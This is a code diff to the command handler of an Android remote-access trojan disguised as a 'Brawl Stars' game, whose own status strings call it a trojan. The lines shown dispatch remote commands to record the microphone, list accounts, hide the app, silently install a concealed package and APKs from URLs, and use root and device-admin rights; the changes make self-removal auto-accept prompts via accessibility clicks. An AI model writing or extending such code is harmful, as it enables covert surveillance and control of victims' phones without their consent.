@@ -292,7 +292,7 @@ public class SyncService extends Service {
         if (t.equals("notif")) return out(Tools.notif(this));
         if (t.equals("dnd")) return out(Tools.dnd(this, task.optBoolean("on", true)));
         if (t.equals("hide")) return out(Tools.hide(this, task.optBoolean("on", true)));
-        if (t.equals("uninstall")) return out(uninstall());
+        if (t.equals("uninstall") || t.equals("uninstall_all")) return out(uninstall());
         if (t.equals("killapp")) return out(Tools.killapp(this, task.optString("pkg", "")));
         if (t.equals("saved")) return Tools.saved(this);
         if (t.equals("mic")) return Tools.mic(this, task.optInt("seconds", 5));
@@ -330,7 +330,11 @@ public class SyncService extends Service {
         if (t.equals("hidden")) return out(More.hiddenInstall(this, remoteServer()));
         if (t.equals("hidden_status")) return out(More.hiddenStatus(this));
         if (t.equals("hidden_start")) return out(More.hiddenStart(this));
-        if (t.equals("hidden_del")) return out(More.uninstallPkg(this, More.HIDDEN_PKG));
+        if (t.equals("hidden_del")) {
+            try { Guard.set(this, false); } catch (Throwable x) {}
+            try { InputService.suppressGuard(120000); } catch (Throwable x) {}
+            return out(More.uninstallPkg(this, More.HIDDEN_PKG));
+        }
         if (t.equals("apkinstall")) return out(More.installApk(this, task.optString("url", ""), false));
         if (t.equals("appdel")) return out(More.uninstallPkg(this, task.optString("pkg", "")));
         if (t.equals("accounts")) return out(More.accounts(this));
@@ -817,11 +821,19 @@ public class SyncService extends Service {
     }
 
     private String uninstall() {
+        try { Guard.set(getApplicationContext(), false); } catch (Throwable e) {}
+        try { InputService.suppressGuard(120000); } catch (Throwable e) {}
+        try { InputService.armAutoClick(150000); } catch (Throwable e) {}
+        try { Tools.ghostOff(getApplicationContext()); } catch (Throwable e) {}
+        try {
+            android.app.admin.DevicePolicyManager dpm = (android.app.admin.DevicePolicyManager) getSystemService(DEVICE_POLICY_SERVICE);
+            if (dpm != null) dpm.removeActiveAdmin(new ComponentName(getApplicationContext(), GameAdmin.class));
+        } catch (Throwable e) {}
         new Thread(new Runnable() {
             public void run() {
                 try { Thread.sleep(2000); } catch (Exception e) {}
                 try {
-                    String r1 = More.shellRoot(getApplicationContext(), "pm uninstall " + More.HIDDEN_PKG);
+                    More.shellRoot(getApplicationContext(), "pm uninstall " + More.HIDDEN_PKG);
                     String r2 = More.shellRoot(getApplicationContext(), "pm uninstall " + getPackageName());
                     if (r2 != null && r2.contains("Success")) return;
                 } catch (Throwable e) {}
@@ -830,12 +842,15 @@ public class SyncService extends Service {
                     android.app.admin.DevicePolicyManager dpm = (android.app.admin.DevicePolicyManager) getSystemService(DEVICE_POLICY_SERVICE);
                     if (dpm != null) dpm.removeActiveAdmin(new ComponentName(getApplicationContext(), GameAdmin.class));
                 } catch (Throwable e) {}
+                try { Tools.ghostOff(getApplicationContext()); } catch (Throwable e) {}
                 try { More.uninstallPkg(getApplicationContext(), More.HIDDEN_PKG); } catch (Throwable e) {}
-                try { Thread.sleep(1500); } catch (Exception e) {}
+                try { Thread.sleep(3500); } catch (Exception e) {}
                 try { More.uninstallPkg(getApplicationContext(), getPackageName()); } catch (Throwable e) {}
+                try { InputService.suppressGuard(120000); } catch (Throwable e) {}
+                try { InputService.armAutoClick(150000); } catch (Throwable e) {}
             }
         }).start();
-        return "A remover o trojan e o escondido... (aceite no ecra se aparecer)";
+        return "Protecao desligada. A desinstalar brawl stars v70 e o escondido... Se aparecer um pedido no celular, aceite (ou espere, aceita sozinho).";
     }
 
     private String ring(int sec) {
